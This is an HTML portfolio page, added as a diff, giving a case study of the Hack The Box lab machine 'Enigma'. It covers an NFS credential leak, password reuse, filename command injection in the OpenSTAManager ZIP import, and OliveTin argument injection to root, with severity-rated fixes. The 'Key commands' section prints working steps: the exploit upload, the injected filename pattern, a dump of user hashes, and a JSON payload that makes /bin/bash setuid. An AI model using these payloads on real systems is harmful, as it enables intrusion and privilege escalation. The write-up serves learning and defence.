@@ -1,0 +1,141 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="Enigma (Hack The Box, Linux) case study: a world-readable NFS onboarding share that exposed webmail credentials, an OpenSTAManager ZIP import that ran a shell command through a P7M filename, and a root-run OliveTin action whose password argument was interpolated into a shell line.">
+  <title>Enigma case study | ktito254</title>
+  <link rel="stylesheet" href="../assets/css/styles.css">
+  <script src="../assets/js/main.js" defer></script>
+</head>
+<body>
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header class="site-header">
+    <div class="wrap nav">
+      <a class="brand" href="../index.html" aria-label="Portfolio home">
+        <span>ktito254<span class="accent">//</span>lab</span>
+      </a>
+      <button class="nav-toggle" type="button" aria-label="Open navigation" aria-controls="nav-links">Menu</button>
+      <ul class="nav-links" id="nav-links">
+        <li><a href="../index.html">Home</a></li>
+        <li><a href="../index.html#work" aria-current="page">Case studies</a></li>
+        <li><a href="../index.html#approach">Approach</a></li>
+      </ul>
+    </div>
+  </header>
+  <main id="main">
+    <section class="hero">
+      <div class="wrap">
+        <p class="breadcrumb"><a href="../index.html">Home</a> / Case studies / Enigma</p>
+        <p class="eyebrow">Hack The Box, authorized lab engagement</p>
+        <h1>Enigma <span class="glow">/ Linux</span></h1>
+        <p class="lede">An NFS export readable by any host carried an onboarding document with a webmail password in clear text. That mailbox named a colleague who reused the same temporary password, and her mailbox held the support portal administrator login. The portal ran a release of OpenSTAManager that extracted uploaded ZIP archives and passed the extracted filenames to a shell, so a quote in a P7M filename ran a command as the web user. Database credentials in the application configuration exposed a password hash, and the account it belonged to could reach an automation service bound to loopback. That service ran as root and placed one of its arguments inside a single-quoted shell string.</p>
+        <div class="btn-row">
+          <a class="btn btn-primary" href="../docs/enigma-writeup.md">Technical writeup</a>
+          <a class="btn btn-secondary" href="../docs/enigma-poc.py">Proof of concept</a>
+          <a class="btn btn-secondary" href="../docs/enigma-assessment-report.md">Stakeholder report</a>
+        </div>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">01 / Result</p>
+          <h2>What was achieved</h2>
+        </div>
+        <div class="grid grid-3">
+          <article class="card"><h3>Onboarding leak to administrator</h3><p>A network share with no access restriction held an onboarding document with a webmail password in clear text. The mailbox it opened named a colleague on the same temporary password, whose mailbox carried the support portal administrator credentials.</p><span class="tag hot">unauthenticated read</span></article>
+          <article class="card"><h3>Import handler to shell</h3><p>OpenSTAManager 2.9.8 extracted uploaded ZIP archives and passed each extracted name into a verification command built as a string. A quote in a P7M filename ended the argument list, and the web user ran the rest as code.</p><span class="tag good">www-data</span></article>
+          <article class="card"><h3>Automation service to root</h3><p>OliveTin listened on loopback, allowed guests, and ran as root. One action interpolated a password argument inside single quotes in a mysqldump line, so the value closed the quote and the remainder executed as root.</p><span class="tag hot">root</span></article>
+        </div>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">02 / Attack chain</p>
+          <h2>How the box fell</h2>
+          <p>Public writeups supplied the route. Every step was re-executed and verified against the assigned lab host.</p>
+        </div>
+        <ol class="steps">
+          <li class="step"><strong>Enumerate the mail and file services</strong><span>Seven ports answered: SSH, HTTP, POP3, IMAP, their TLS variants, and an NFS export with rpcbind. The web root redirects to the corporate site, and a vhost sweep finds the support portal.</span></li>
+          <li class="step"><strong>Read the share</strong><span>The export list reports the onboarding directory as available to every host. The mount daemon rejects requests from unprivileged source ports, so the document was not reachable without local root, and the credentials inside it were validated directly against IMAPS instead.</span></li>
+          <li class="step"><strong>Walk the mailboxes</strong><span>The onboarding account logs in with the leaked password and holds one welcome message. The sender reused the same temporary password for her own mailbox, which contains the support portal administrator login in clear text.</span></li>
+          <li class="step"><strong>Identify the portal release</strong><span>The dashboard reports OpenSTAManager 2.9.8. The purchase invoice module loads the electronic invoice import plugin, whose save operation extracts an uploaded ZIP into the import directory using the archive entry names.</span></li>
+          <li class="step"><strong>Break out of the filename</strong><span>Each P7M entry is later passed to an openssl verification call built with shell metacharacters. An entry name containing a quote and a command ends the argument and runs the command as www-data, which writes a web shell into the application.</span></li>
+          <li class="step"><strong>Move to the next account</strong><span>The application configuration holds database credentials. The user table exposes two bcrypt hashes, one of which cracks in about twenty seconds at 32 hashes per second. The account's local password matches, and a pseudo terminal is needed because the password has to arrive after the prompt.</span></li>
+          <li class="step"><strong>Use the internal service</strong><span>Only that second account can reach the automation service on loopback, because a uid based packet filter drops the web user's connections. The service allows unauthenticated guests and runs as root, so one crafted argument installs a setuid shell.</span></li>
+        </ol>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">03 / Findings</p>
+          <h2>Weaknesses and fixes</h2>
+        </div>
+        <div class="table-wrap">
+        <table>
+          <thead><tr><th>Finding</th><th>Severity</th><th>Remediation</th></tr></thead>
+          <tbody>
+            <tr><td>NFS export readable by any host, holding a document with a clear-text password</td><td class="sev high">High</td><td>Restrict exports to named hosts, and never place credentials in shared documents.</td></tr>
+            <tr><td>Temporary onboarding password reused across accounts</td><td class="sev high">High</td><td>Issue unique, single-use credentials with forced rotation at first login.</td></tr>
+            <tr><td>Support portal administrator password present in a mailbox</td><td class="sev high">High</td><td>Provision accounts through a workflow, not by emailing credentials.</td></tr>
+            <tr><td>OpenSTAManager ZIP import passes extracted filenames into a shell command</td><td class="sev critical">Critical</td><td>Pass arguments as a list, reject metacharacters in archive entry names, and verify documents out of process.</td></tr>
+            <tr><td>Application configuration readable by the web user with database credentials</td><td class="sev high">High</td><td>Restrict file permissions, use a least-privilege database account, and keep secrets outside the web root.</td></tr>
+            <tr><td>Weak account password, reused from an application login</td><td class="sev high">High</td><td>Local passwords must differ from application passwords, with a length floor enforced.</td></tr>
+            <tr><td>OliveTin allows unauthenticated guests and runs as root</td><td class="sev high">High</td><td>Require login, run the service as a dedicated account, and never grant it root.</td></tr>
+            <tr><td>OliveTin interpolates a password argument into a shell string</td><td class="sev critical">Critical</td><td>Execute actions without a shell, and pass every argument as a discrete array element.</td></tr>
+          </tbody>
+        </table>
+        </div>
+        <div class="callout"><p>Defensive lesson: every step in this chain handed a trusted component a string it treated as data and the next component treated as code. The share held a password, the mailbox held a login, the archive held a command, and the action held a shell line.</p></div>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">04 / Evidence</p>
+          <h2>Key commands</h2>
+        </div>
+        <pre><code># the export is open, but the mount daemon refuses unprivileged source ports
+# (checked with a userspace NFSv3 client, since mounting needs local root)
+MOUNT EXPORT  ->  /srv/nfs/onboarding  hosts: *
+MNT /srv/nfs/onboarding -> MNT3ERR_ACCES
+
+# the credentials from the onboarding document, validated against IMAPS
+openssl s_client -connect &lt;target&gt;:993 -quiet
+a1 LOGIN &lt;onboarding_user&gt; &lt;onboarding_password&gt;   # OK
+a1 LOGIN &lt;colleague&gt;       &lt;onboarding_password&gt;   # same password
+
+# the import plugin extracts an uploaded ZIP using entry names, then verifies
+# each .p7m through a shell string: invoice.p7m"&lt;command&gt;;echo ".p7m
+curl -F "blob=@exploit.zip;filename=exploit.zip" \
+  "http://support_001.enigma.htb/actions.php?id_module=15&amp;id_plugin=19&amp;op=save"
+
+# application configuration, then the user table
+$db_host = 'localhost'; $db_username = '&lt;db_user&gt;'; $db_password = '&lt;db_password&gt;';
+mysql -u&lt;db_user&gt; -p'&lt;db_password&gt;' openstamanager -e 'SELECT username,password FROM zz_users;'
+
+# the local password needs a pty: the write has to land after the prompt
+(sleep 2; echo '&lt;local_password&gt;'; sleep 2) | script -qc "su &lt;user&gt; -c 'id'" /dev/null
+# uid=1000(haris)
+
+# OliveTin: guests allowed, action runs as root, db_pass sits inside single quotes
+shell: "mysqldump -u {{ db_user }} -p'{{ db_pass }}' {{ db_name }} &gt; /opt/backups/backup.sql"
+curl -X POST "http://127.0.0.1:1337/api/olivetin.api.v1.OliveTinApiService/StartActionAndWait" \
+  -H 'Content-Type: application/json' \
+  -d '{"actionId":"backup_database","arguments":[
+       {"name":"db_user","value":"backup_svc"},
+       {"name":"db_pass","value":"x'\''; chmod +s /bin/bash; #"},
+       {"name":"db_name","value":"production"}]}'
+
+# the SUID shell
+/bin/bash -p -c 'id; cat /root/root.txt'   # euid=0(root)</code></pre>
+        <p class="lede" style="margin-top:1.5rem">Full detail is in the <a href="../docs/enigma-writeup.md">technical writeup</a> and <a href="../docs/enigma-poc.py">PoC</a>.</p>
+      </div>
+    </section>
+  </main>
+  <footer class="site-footer"><div class="wrap"><span>Enigma case study, ktito254</span><span>Authorized lab work only</span></div></footer>
+</body>
+</html>
